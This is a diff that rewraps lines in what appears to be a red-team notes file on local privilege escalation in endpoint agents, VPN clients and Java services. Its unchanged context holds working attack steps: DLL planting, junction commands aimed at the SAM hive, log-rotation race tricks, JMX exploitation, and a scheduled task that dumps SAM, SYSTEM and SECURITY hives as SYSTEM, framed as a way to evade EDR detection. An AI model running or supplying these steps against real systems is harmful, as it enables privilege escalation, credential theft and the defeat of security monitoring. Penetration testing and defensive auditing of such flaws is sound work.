@@ -6,7 +6,8 @@
 
 **P1 — SYSTEM exec from unprivileged user**
 
-Endpoint agents run as SYSTEM + load DLLs from user-writable paths (`C:\Windows\Temp\`, `%LOCALAPPDATA%`).
+Endpoint agents run as SYSTEM + load DLLs from user-writable paths
+(`C:\Windows\Temp\`, `%LOCALAPPDATA%`).
 
 ```markdown
 # Procmon filter:
@@ -25,9 +26,11 @@ BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {
 }
 ```
 
-Place DLL w/ expected filename in writable path → restart agent service → DLL loads as SYSTEM.
+Place DLL w/ expected filename in writable path → restart agent service → DLL
+loads as SYSTEM.
 
-Key: check `%TEMP%`-based paths and agent cache dirs — frequently writable by low-priv users.
+Key: check `%TEMP%`-based paths and agent cache dirs — frequently writable by
+low-priv users.
 
 ---
 
@@ -35,11 +38,14 @@ Key: check `%TEMP%`-based paths and agent cache dirs — frequently writable by 
 
 **P1 — SYSTEM exec via chained primitives**
 
-VPN clients/security agents expose local RPC w/ weak caller validation → chain w/ file operation primitives.
+VPN clients/security agents expose local RPC w/ weak caller validation → chain
+w/ file operation primitives.
 
-**A: Type confusion in RPC param validation** — blank/malformed value bypasses check.
+**A: Type confusion in RPC param validation** — blank/malformed value bypasses
+check.
 
-**B: Arb file delete via symlink race** — service deletes during update/cleanup; junction redirects to arbitrary file.
+**B: Arb file delete via symlink race** — service deletes during update/cleanup;
+junction redirects to arbitrary file.
 
 **C: Delete + Restore = Write primitive:**
 
@@ -48,11 +54,14 @@ VPN clients/security agents expose local RPC w/ weak caller validation → chain
 CreateMountPoint.exe C:\ProgramData\<agent>\temp C:\Windows\System32\config\SAM
 ```
 
-Chain: arb file delete → delete protected system file → trigger updater to restore via privileged write → replace w/ attacker content.
+Chain: arb file delete → delete protected system file → trigger updater to
+restore via privileged write → replace w/ attacker content.
 
-Alternative: delete `wintrust.dll` from System32 → replace w/ malicious version → code signing bypass.
+Alternative: delete `wintrust.dll` from System32 → replace w/ malicious version
+→ code signing bypass.
 
-Tool: `symboliclink-testing-tools` (James Forshaw) — junction/symlink creation w/o `SeCreateSymbolicLinkPrivilege`.
+Tool: `symboliclink-testing-tools` (James Forshaw) — junction/symlink creation
+w/o `SeCreateSymbolicLinkPrivilege`.
 
 ---
 
@@ -60,7 +69,8 @@ Tool: `symboliclink-testing-tools` (James Forshaw) — junction/symlink creation
 
 **P1 — SYSTEM arb file overwrite**
 
-SYSTEM service creates log in user-writable location; log rotation = two-step (rename + create) → race window.
+SYSTEM service creates log in user-writable location; log rotation = two-step
+(rename + create) → race window.
 
 ```cmd
 :: Point .log.1 destination at SYSTEM-protected DLL
@@ -76,7 +86,8 @@ Chain w/ DLL planting: overwrite SYSTEM-loaded DLL → full code exec.
 
 **P1 — RCE via unauthenticated management interface**
 
-Java services expose JMX on localhost w/o auth → any local OS user connects + executes code as service account.
+Java services expose JMX on localhost w/o auth → any local OS user connects +
+executes code as service account.
 
 ```bash
 ss -tlnp | grep -E '5555|9999|1099'
@@ -100,7 +111,8 @@ Check service account sudo privileges → escalate to root.
 
 **P2 — Post-compromise credential extraction**
 
-EDRs correlate `OpenProcess(lsass) + MiniDumpWriteDump` by calling process. Decorrelation: task scheduler runs dump, offline parse on attacker machine.
+EDRs correlate `OpenProcess(lsass) + MiniDumpWriteDump` by calling process.
+Decorrelation: task scheduler runs dump, offline parse on attacker machine.
 
 ```cmd
 schtasks /create /SC ONCE /ST 00:00 /RU "NT AUTHORITY\SYSTEM" /TN "UpdateTask" /TR "cmd.exe /c reg save HKLM\SYSTEM C:\temp\sys.hiv && reg save HKLM\SAM C:\temp\sam.hiv && reg save HKLM\SECURITY C:\temp\sec.hiv"
@@ -162,16 +174,24 @@ secedit /export /cfg c:\temp\gp.cfg
 findstr /i "SeRelabelPrivilege" c:\temp\gp.cfg
 ```
 
-Group Policy sometimes grants `SeRelabelPrivilege` to `Users` group — check on every Windows target.
+Group Policy sometimes grants `SeRelabelPrivilege` to `Users` group — check on
+every Windows target.
 
 ---
 
 ## Key Takeaways
 
-1. DLL hijacking prevalent: endpoint agents/VPN clients load from `%TEMP%`/`%LOCALAPPDATA%` — always audit DLL search order w/ Procmon
-2. Symlink/junction races = universal primitive: TOCTOU in log rotation, cleanup, updates exploitable via `symboliclink-testing-tools`
-3. RPC interfaces need caller validation: enumerate local RPC endpoints, test for unauth access + type confusion
-4. JMX = common escalation vector: scan ports 1099, 5555, 9999 on every Java host
-5. EDR bypass via decorrelation: schedule on target, parse off target → defeats process-correlation detection
-6. macOS PKG scripts run as root: inspect postinstall/preinstall before installing
-7. SeRelabelPrivilege underestimated: check GP User Rights Assignments on every Windows target
+1. DLL hijacking prevalent: endpoint agents/VPN clients load from
+   `%TEMP%`/`%LOCALAPPDATA%` — always audit DLL search order w/ Procmon
+2. Symlink/junction races = universal primitive: TOCTOU in log rotation,
+   cleanup, updates exploitable via `symboliclink-testing-tools`
+3. RPC interfaces need caller validation: enumerate local RPC endpoints, test
+   for unauth access + type confusion
+4. JMX = common escalation vector: scan ports 1099, 5555, 9999 on every Java
+   host
+5. EDR bypass via decorrelation: schedule on target, parse off target → defeats
+   process-correlation detection
+6. macOS PKG scripts run as root: inspect postinstall/preinstall before
+   installing
+7. SeRelabelPrivilege underestimated: check GP User Rights Assignments on every
+   Windows target
